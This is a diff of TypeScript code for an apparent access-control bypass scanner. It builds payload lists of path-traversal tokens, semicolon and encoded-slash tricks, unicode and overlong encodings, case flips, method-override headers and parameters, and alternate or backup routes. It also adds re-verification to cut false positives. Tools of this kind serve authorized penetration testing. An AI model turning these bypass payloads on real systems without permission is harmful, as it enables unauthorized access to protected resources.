-        ['\\..\\', 2], ['..\\', 2], [';foo=bar', 2], [';%2f..', 2], [';%2f..%2f', 2],
-        [';/..', 2], [';/../..', 2], [';/.%2e', 2], ['.randomstring', 2], ['*', 2],
-        ['?', 2], ['??', 2], ['#', 2], ['%23', 2], ['%3f', 2], ['%20', 2],
-        ['%09', 2], ['%0d', 2], ['%0a', 2], ['%00', 2], ['.', 2], ['..', 2],
-        ['///', 2], [';%09', 2], [';x', 2],
-    ];
-    for (const [token, priority] of midPathTokens) {
-        add('Mid-path Injection', `Mid-path: /${token}/${file}`, {
-            url: origin,
-            pathOverride: withPath(`${dir}${token}/${file}`),
-            priority,
-        });
+    for (const token of MID_PATH_TOKENS) {
+        const priority: 1 | 2 = ['..;', '.;', ';', '%2e', '%2e%2e', '%ef%bc%8f', '//', '..;/..;', '..%2f', '.%2e'].includes(token) ? 1 : 2;
+        addPath('Mid-path Injection', variant => `Mid-path: ${variant}`, mid(token), `mid:${token}`, priority);
     }
 
     // ═══════════════════════════════════════════
     // 4c. END-PATH MANIPULATION
     // ═══════════════════════════════════════════
-    const endPathTokens: string[] = [
-        '/.', '/..', '/...', '/', '//', '///', '/;', '/;/', '/.;', '/.;/', '/..;/',
-        '/..;', '/%2e', '/%2e%2e', '/%2f', '/%5c', '/%ef%bc%8f', '/..%2f', '/..%5c',
-        '/%00', '/%ff', '/.randomstring', '~', '*', '::$DATA', '%20', '%09', '%00',
-        '%0d', '%0a', '?', '??', '#', '%23', '%3f', '.json', '.html', '.php',
-        '.asp', '.aspx', '.jsp', '.xml', '.txt', '.bak', '.old', '.swp',
-    ];
-    for (const token of [...new Set(endPathTokens)]) {
-        add('Path Manipulation', `End-path: ${p}${token}`, {
-            url: origin,
-            pathOverride: withPath(`${p}${token}`),
-            priority: 2,
-        });
+    for (const token of END_PATH_TOKENS) {
+        addPath('Path Manipulation', variant => `End-path: ${variant}`, suffix(token), `end:${token}`, 2);
+    }
+    for (const token of BACKUP_SUFFIXES) {
+        addPath('Path Manipulation', variant => `Backup: ${variant}`, suffix(token), `backup:${token}`, 3);
     }
 
     // ═══════════════════════════════════════════
@@ -1043,63 +1119,62 @@ function buildTestCases(origin: string, pathname: string, search: string, cleanP
     // ═══════════════════════════════════════════
     // Flipping one character at a time is more surgical than upper/lower-casing
     // the whole segment and defeats naive case-sensitive ACL string compares.
+    const flipAt = (value: string, index: number) => {
+        const ch = value[index];
+        if (!ch || !/[a-zA-Z]/.test(ch)) return value;
+        return value.slice(0, index)
+            + (ch === ch.toLowerCase() ? ch.toUpperCase() : ch.toLowerCase())
+            + value.slice(index + 1);
+    };
     if (file.length <= 32) {
         for (let i = 0; i < file.length; i++) {
-            const ch = file[i];
-            if (!/[a-zA-Z]/.test(ch)) continue;
-            const flipped = file.slice(0, i)
-                + (ch === ch.toLowerCase() ? ch.toUpperCase() : ch.toLowerCase())
-                + file.slice(i + 1);
-            add('Case Flipping', `Case flip: ${flipped}`, {
-                url: origin,
-                pathOverride: withPath(`${dir}${flipped}`),
-                priority: 3,
-            });
+            if (!/[a-zA-Z]/.test(file[i])) continue;
+            const flipped = flipAt(file, i);
+            const transform = (base: string) => {
+                const { dir: parent, segment } = splitBase(base);
+                return `${parent}${flipAt(segment, i)}`;
+            };
+            addPath('Case Flipping', () => `Case flip: ${flipped}`, transform, `case-flip:${i}`, 3);
         }
     }
 
     // ═══════════════════════════════════════════
     // 4e. BUG-BOUNTY TIPS (real-world reported bypasses)
     // ═══════════════════════════════════════════
-    const bugBountyPaths = [
-        `/${p.replace(/^\//, '')}/.randomstring`,
-        `/${p.replace(/^\//, '')}..;/`,
-        `/${p.replace(/^\//, '')}..;`,
-        `/.;/${p.replace(/^\//, '')}`,
-        `/.;/${p.replace(/^\//, '')}/.;/`,
-        `/;foo=bar/${p.replace(/^\//, '')}`,
-        `/%ef%bc%8f${p.replace(/^\//, '')}`,
-        `/%ef%bc%8f${p.replace(/^\//, '')}/.`,
-        `/%2e/${p.replace(/^\//, '')}`,
-        `//${p.replace(/^\//, '')}//`,
-        `/./${p.replace(/^\//, '')}/./`,
+    const bugBountyTransforms: Array<[string, (base: string) => string, 1 | 2]> = [
+        ['dot-random-suffix', (base) => `/${splitBase(base).rel}/.randomstring`, 1],
+        ['dotdot-semicolon-suffix', (base) => `/${splitBase(base).rel}..;/`, 1],
+        ['dotdot-semicolon-noslash', (base) => `/${splitBase(base).rel}..;`, 1],
+        ['dot-semicolon-prefix', (base) => `/.;/${splitBase(base).rel}`, 1],
+        ['dot-semicolon-both', (base) => `/.;/${splitBase(base).rel}/.;/`, 1],
+        ['semicolon-foo-prefix', (base) => `/;foo=bar/${splitBase(base).rel}`, 1],
+        ['fullwidth-prefix', (base) => `/%ef%bc%8f${splitBase(base).rel}`, 1],
+        ['fullwidth-prefix-dot', (base) => `/%ef%bc%8f${splitBase(base).rel}/.`, 1],
+        ['encoded-dot-prefix', (base) => `/%2e/${splitBase(base).rel}`, 1],
+        ['double-slash-both', (base) => `//${splitBase(base).rel}//`, 2],
+        ['dot-both', (base) => `/./${splitBase(base).rel}/./`, 2],
     ];
-    for (const path of bugBountyPaths) {
-        add('Bug Bounty Tips', `Tip: ${path}`, {
-            url: origin,
-            pathOverride: withPath(path),
-            priority: 1,
-        });
+    for (const [id, transform, priority] of bugBountyTransforms) {
+        addPath('Bug Bounty Tips', variant => `Tip: ${variant}`, transform, `tip:${id}`, priority);
     }
 
     // ═══════════════════════════════════════════
     // 5. UNICODE NORMALIZATION
     // ═══════════════════════════════════════════
-    const unicodeVariants = [
-        { name: 'Full-width slash ／', path: p.replace(/\//g, '\uFF0F') },
-        { name: 'Full-width dot ．', path: p.replace(/\./g, '\uFF0E') },
-        { name: 'Full-width slash encoded', path: p.replace(/\//g, '%ef%bc%8f') },
-        { name: 'Overlong / (%c0%af)', path: p.replace(/\//g, '%c0%af') },
-        { name: 'Overlong / (%e0%80%af)', path: p.replace(/\//g, '%e0%80%af') },
-        { name: 'Overlong . (%c0%ae)', path: `${dir}%c0%ae%c0%ae/${file}` },
-        { name: 'Full-width slash + traversal', path: `${p}/%ef%bc%8f..%ef%bc%8f` },
+    const unicodeTransforms: Array<[string, (base: string) => string]> = [
+        ['fullwidth-slash', (base) => base.replace(/\//g, '\uFF0F')],
+        ['fullwidth-dot', (base) => base.replace(/\./g, '\uFF0E')],
+        ['fullwidth-slash-encoded', (base) => base.replace(/\//g, '%ef%bc%8f')],
+        ['overlong-slash-c0', (base) => base.replace(/\//g, '%c0%af')],
+        ['overlong-slash-e0', (base) => base.replace(/\//g, '%e0%80%af')],
+        ['overlong-dot', (base) => {
+            const { dir: parent, segment } = splitBase(base);
+            return `${parent}%c0%ae%c0%ae/${segment}`;
+        }],
+        ['fullwidth-slash-traversal', (base) => `${splitBase(base).clean}/%ef%bc%8f..%ef%bc%8f`],
     ];
-    for (const variant of unicodeVariants) {
-        add('Unicode Normalization', `Unicode: ${variant.name}`, {
-            url: origin,
-            pathOverride: withPath(variant.path),
-            priority: 2,
-        });
+    for (const [id, transform] of unicodeTransforms) {
+        addPath('Unicode Normalization', variant => `Unicode: ${variant}`, transform, `unicode:${id}`, 2);
     }
 
     // ═══════════════════════════════════════════
@@ -1111,11 +1186,7 @@ function buildTestCases(origin: string, pathname: string, search: string, cleanP
         '.', '..', 'home', 'main', 'portal', 'panel', 'console',
     ];
     for (const sub of subPaths) {
-        add('Sub-path Fuzzing', `Sub-path: ${p}/${sub}`, {
-            url: origin,
-            pathOverride: withPath(`${p}/${sub}`),
-            priority: 3,
-        });
+        addPath('Sub-path Fuzzing', variant => `Sub-path: ${variant}`, suffix(`/${sub}`), `sub:${sub}`, 3);
     }
 
     // ═══════════════════════════════════════════
@@ -1137,13 +1208,26 @@ function buildTestCases(origin: string, pathname: string, search: string, cleanP
         });
     }
 
-    const overrideHeaders = ['X-HTTP-Method-Override', 'X-HTTP-Method', 'X-Method-Override', 'X-Original-Method', 'X-Forwarded-Method'];
-    for (const header of overrideHeaders) {
-        for (const value of ['GET', 'POST', 'PUT', 'PATCH', 'DELETE', 'CONNECT']) {
+    const withQueryParam = (url: string, name: string, value: string) =>
+        `${url}${url.includes('?') ? '&' : '?'}${name}=${value}`;
+
+    for (const header of METHOD_OVERRIDE_HEADERS) {
+        for (const value of [...METHOD_OVERRIDE_VALUES, 'CONNECT']) {
             add('Method Override', `${header}: ${value}`, {
                 url: baseTarget,
                 headers: { [header]: value },
                 priority: 1,
+            });
+        }
+    }
+
+    // Framework-level method tunnelling: `_method` in the query string is
+    // honoured by Rails, Laravel, Symfony and several API gateways.
+    for (const param of METHOD_OVERRIDE_PARAMS) {
+        for (const value of ['GET', 'POST', 'PUT', 'DELETE', 'PATCH', 'OPTIONS']) {
+            add('Method Override', `?${param}=${value}`, {
+                url: withQueryParam(baseTarget, param, value),
+                priority: 2,
             });
         }
     }
@@ -1162,6 +1246,15 @@ function buildTestCases(origin: string, pathname: string, search: string, cleanP
         headers: { 'X-Method-Override': 'GET', 'Content-Type': 'application/x-www-form-urlencoded' },
         priority: 1,
     });
+    for (const value of ['GET', 'PUT', 'DELETE', 'PATCH']) {
+        add('Method Override', `POST body _method=${value}`, {
+            url: baseTarget,
+            method: 'POST',
+            body: `_method=${value}`,
+            headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+            priority: 2,
+        });
+    }
 
     // ═══════════════════════════════════════════
     // 8. PROTOCOL VERSIONS & REQUEST SHAPE
@@ -1418,39 +1511,35 @@ function buildTestCases(origin: string, pathname: string, search: string, cleanP
     // ═══════════════════════════════════════════
     // 17. API VERSIONING / ALTERNATE ROUTES
     // ═══════════════════════════════════════════
-    const alternateRoutes = [
-        `/v1${p}`,
-        `/v2${p}`,
-        `/v3${p}`,
-        `/api${p}`,
-        `/api/v1${p}`,
-        `/api/v2${p}`,
-        `/internal${p}`,
-        `/private${p}`,
-        `/debug${p}`,
-        `/old${p}`,
-        `/new${p}`,
-        `/staging${p}`,
-        `/test${p}`,
-        `/dev${p}`,
-        `/rest${p}`,
-        `/graphql${p}`,
-        `${p}.bak`,
-        `${p}.old`,
-        `${p}.orig`,
-        `${p}.save`,
-        `${p}.swp`,
-        `${p}~`,
-        `${p}.1`,
-        `${p}.2`,
-        `${p}_backup`,
+    const alternateRouteTransforms: Array<[string, (base: string) => string]> = [
+        ['v1', (base) => `/v1${splitBase(base).clean}`],
+        ['v2', (base) => `/v2${splitBase(base).clean}`],
+        ['v3', (base) => `/v3${splitBase(base).clean}`],
+        ['api', (base) => `/api${splitBase(base).clean}`],
+        ['api-v1', (base) => `/api/v1${splitBase(base).clean}`],
+        ['api-v2', (base) => `/api/v2${splitBase(base).clean}`],
+        ['internal', (base) => `/internal${splitBase(base).clean}`],
+        ['private', (base) => `/private${splitBase(base).clean}`],
+        ['debug', (base) => `/debug${splitBase(base).clean}`],
+        ['old', (base) => `/old${splitBase(base).clean}`],
+        ['new', (base) => `/new${splitBase(base).clean}`],
+        ['staging', (base) => `/staging${splitBase(base).clean}`],
+        ['test', (base) => `/test${splitBase(base).clean}`],
+        ['dev', (base) => `/dev${splitBase(base).clean}`],
+        ['rest', (base) => `/rest${splitBase(base).clean}`],
+        ['graphql', (base) => `/graphql${splitBase(base).clean}`],
+        ['bak', (base) => `${splitBase(base).clean}.bak`],
+        ['old-file', (base) => `${splitBase(base).clean}.old`],
+        ['orig', (base) => `${splitBase(base).clean}.orig`],
+        ['save', (base) => `${splitBase(base).clean}.save`],
+        ['swp', (base) => `${splitBase(base).clean}.swp`],
+        ['tilde', (base) => `${splitBase(base).clean}~`],
+        ['one', (base) => `${splitBase(base).clean}.1`],
+        ['two', (base) => `${splitBase(base).clean}.2`],
+        ['backup', (base) => `${splitBase(base).clean}_backup`],
     ];
-    for (const route of alternateRoutes) {
-        add('API Versioning', `Route: ${route}`, {
-            url: origin,
-            pathOverride: withPath(route),
-            priority: 3,
-        });
+    for (const [id, transform] of alternateRouteTransforms) {
+        addPath('API Versioning', variant => `Route: ${variant}`, transform, `route:${id}`, 3);
     }
 
     // ═══════════════════════════════════════════
@@ -1986,7 +2075,10 @@ export const handler = async (req: Request): Promise<Response> => {
                     let timedOut = false;
                     let controlProbes = 0;
                     let falsePositivesFiltered = 0;
+                    let reverified = 0;
+                    let unstableFiltered = 0;
                     const controlCache = new Map<string, RawResponse | null>();
+                    const verificationCache = new Map<string, 'stable' | 'unstable'>();
                     const controlPath = `/authunt-control-${Date.now().toString(36)}-${Math.random().toString(36).slice(2, 8)}`;
 
                     const context: EvaluationContext = {
@@ -1999,19 +2091,28 @@ export const handler = async (req: Request): Promise<Response> => {
                         request: (url, options = {}) => rawHTTPRequest(url, { timeoutMs: perRequestTimeout, ...options }),
                     };
 
-                    // Technique shape without path-specific values: all path
-                    // variants share one control probe, and all header values
-                    // of the same header share one, so calibration stays cheap.
+                    // Technique shape without path-specific values: variants that
+                    // share a shape share one control probe, but each encoded /
+                    // case / unicode shape gets its own calibrated control.
                     const controlKeyFor = (test: TestCase) => [
                         test.method,
                         Object.keys(test.headers || {}).sort().join(','),
                         (test.rawHeaders || []).map(([key]) => key).sort().join(','),
+                        (test.pathHeaders || []).join(',').toLowerCase(),
+                        test.transformId || '',
                         test.httpVersion || '1.1',
                         test.omitHost ? 'no-host' : 'host',
                         test.chunked ? 'chunked' : '',
                         test.absoluteForm ? 'absolute' : '',
                         test.pathOverride !== undefined ? 'path' : 'url',
                     ].join('|');
+
+                    const controlPathBases = [
+                        cleanPath,
+                        pathname,
+                        pathname.replace(/\/+$/, ''),
+                        pathname.replace(/\/+$/, '') || '/',
+                    ].filter(Boolean);
 
                     for (let i = 0; i < selectedTests.length; i += concurrencyLimit) {
                         if (Date.now() >= overallDeadline) {
@@ -2047,10 +2148,19 @@ export const handler = async (req: Request): Promise<Response> => {
                                 const needsControl = evaluation.success ||
                                     (evaluation.kind === 'partial' && response.status >= 200 && response.status < 300);
 
-                                if (needsControl && controlProbes < 120) {
+                                if (needsControl) {
                                     const controlKey = controlKeyFor(test);
                                     if (!controlCache.has(controlKey)) {
-                                        const controlTest = buildControlTest(test, cleanPath, controlPath);
+                                        // Every distinct path shape needs its own
+                                        // control. If the budget is exhausted we
+                                        // drop the candidate instead of reporting an
+                                        // uncalibrated 200 — a missed bypass is safer
+                                        // than a false positive.
+                                        if (controlProbes >= 240) {
+                                            falsePositivesFiltered++;
+                                            return null;
+                                        }
+                                        const controlTest = buildControlTest(test, controlPathBases, controlPath);
                                         const controlResponse = await context.request(controlTest.url, {
                                             method: controlTest.method,
                                             headers: controlTest.headers,
@@ -2075,6 +2185,68 @@ export const handler = async (req: Request): Promise<Response> => {
                                     }
                                 }
 
+                                // High/medium candidates get one fresh re-request.
+                                // Genuine bypasses are stable; a one-off 200 from a
+                                // flaky edge node or a rate limiter must not become a
+                                // confident finding. Results are cached by response
+                                // shape, so 60 techniques returning the same admin
+                                // page cost a single confirmation request.
+                                let confidence = evaluation.confidence;
+                                let verificationNote = '';
+                                if (evaluation.success &&
+                                    response.status >= 200 && response.status < 300 &&
+                                    confidence !== 'low' &&
+                                    Date.now() < overallDeadline) {
+                                    const verifyKey = `${response.status}|${quickHash(response.body)}`;
+                                    const cachedVerdict = verificationCache.get(verifyKey);
+                                    if (cachedVerdict === 'unstable') {
+                                        unstableFiltered++;
+                                        return null;
+                                    }
+                                    if (cachedVerdict === 'stable') {
+                                        verificationNote = ' | re-verified';
+                                    } else if (reverified < 60) {
+                                        reverified++;
+                                        requestsSent++;
+                                        const confirm = await context.request(test.url, {
+                                            method: test.method,
+                                            headers: test.headers,
+                                            rawHeaders: test.rawHeaders,
+                                            body: test.body,
+                                            pathOverride: test.pathOverride,
+                                            httpVersion: test.httpVersion,
+                                            omitHost: test.omitHost,
+                                            chunked: test.chunked,
+                                            absoluteForm: test.absoluteForm,
+                                            timeoutMs: perRequestTimeout,
+                                        });
+
+                                        if (!confirm) {
+                                            verificationCache.set(verifyKey, 'stable');
+                                            confidence = 'low';
+                                            verificationNote = ' | re-verify: no response';
+                                        } else if (confirm.status === 401 || confirm.status === 403 || confirm.status >= 500) {
+                                            verificationCache.set(verifyKey, 'unstable');
+                                            unstableFiltered++;
+                                            return null;
+                                        } else if (confirm.status < 200 || confirm.status >= 300) {
+                                            verificationCache.set(verifyKey, 'unstable');
+                                            confidence = 'low';
+                                            verificationNote = ` | re-verify: unstable (HTTP ${confirm.status})`;
+                                        } else {
+                                            const repeatSimilarity = bodySimilarity(confirm.body, makeBaseline(response));
+                                            if (repeatSimilarity < 70) {
+                                                verificationCache.set(verifyKey, 'unstable');
+                                                confidence = 'low';
+                                                verificationNote = ' | re-verify: body changed';
+                                            } else {
+                                                verificationCache.set(verifyKey, 'stable');
+                                                verificationNote = ' | re-verified';
+                                            }
+                                        }
+                                    }
+                                }
+
                                 const result: BypassResult = {
                                     technique: test.technique,
                                     category: test.category,
@@ -2085,11 +2257,11 @@ export const handler = async (req: Request): Promise<Response> => {
                                     contentLength: response.body.length,
                                     success: evaluation.success,
                                     kind: evaluation.kind,
-                                    evidence: evaluation.evidence,
+                                    evidence: evaluation.evidence + verificationNote,
                                     headers: Object.keys(test.headers).length > 0 ? test.headers : undefined,
                                     responseTime: response.time,
                                     isWaf: evaluation.isWaf,
-                                    confidence: evaluation.confidence,
+                                    confidence,
                                     title: evaluation.title || undefined,
                                     method: test.method,
                                     httpVersion: test.httpVersion,
@@ -2113,7 +2285,7 @@ export const handler = async (req: Request): Promise<Response> => {
 
                             const existing = dedupMap.get(dedupKey);
                             if (existing) {
-                                existing.alsoVia = [...(existing.alsoVia || []), result.technique].slice(0, 24);
+                                existing.alsoVia = [...(existing.alsoVia || []), result.technique].slice(0, 64);
                                 deduped++;
                                 send('result_update', existing);
                                 continue;
@@ -2178,11 +2350,13 @@ export const handler = async (req: Request): Promise<Response> => {
                             deduped,
                             controlProbes,
                             falsePositivesFiltered,
+                            reverified,
+                            unstableFiltered,
                             byCategory: categoryCounts,
                             categories: {
                                 headerInjection: byCategory([
                                     'IP Spoofing', 'Host Override', 'URL Override', 'Header Spoofing', 'Multi-Header Combo',
-                                    'Header Duplication', 'Absolute URI',
+                                    'Header Duplication', 'Absolute URI', 'Auth Forgery',
                                 ]),
                                 pathManipulation: byCategory([
                                     'Path Manipulation', 'Unicode Normalization', 'Semicolon Injection', 'Sub-path Fuzzing',
